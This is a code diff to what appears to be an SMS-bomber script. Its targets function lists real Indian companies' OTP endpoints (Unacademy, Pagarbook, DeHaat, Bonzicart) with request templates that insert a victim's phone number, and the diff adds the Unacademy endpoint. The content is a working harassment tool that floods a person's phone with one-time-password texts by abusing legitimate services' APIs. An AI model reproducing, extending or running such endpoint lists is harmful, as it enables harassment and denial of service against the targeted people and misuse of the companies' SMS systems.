@@ -20,6 +20,7 @@ function targets(num) {
   const a = (name, type, url, method, headers, body) => ({ name, type, url, method, headers, body });
 
   return [
+    a("Unacademy","SMS","https://unacademy.com/api/v3/user/user_check/?enable-email=true","POST",{"accept":"*/*","accept-language":"en-US,en;q=0.9","content-type":"application/json"},J({"phone":n,"country_code":"IN","otp_type":1,"email":"","send_otp":true,"is_un_teach_user":false})),
     a("Api","SMS","https://api.pagarbook.com/auth/phone/otp/request?otpSize=6","POST",{"accept":"application/json, text/plain, */*","accept-language":"en-US,en;q=0.9","content-type":"application/json","deviceid":"28fc61a3-5680-44bd-92cd-2de2a380ac92"},J({"phone":n,"language":1})),
     a("Oidc","SMS","https://oidc.agrevolution.in/auth/realms/dehaat/custom/sendOTP","POST",{"accept":"application/json, text/plain, */*","accept-language":"en-US,en;q=0.9","content-type":"application/json"},J({"mobile_number":n,"client_id":"kisan-app"})),
     a("Bonziapi","SMS","https://bonziapi.bonzicart.com/api/v1/buyer/auth/send-otp","POST",{"accept":"application/json, text/plain, */*","content-type":"application/json"},J({"phone":n,"purpose":"signup","fullName":"Vict Vugt"})),
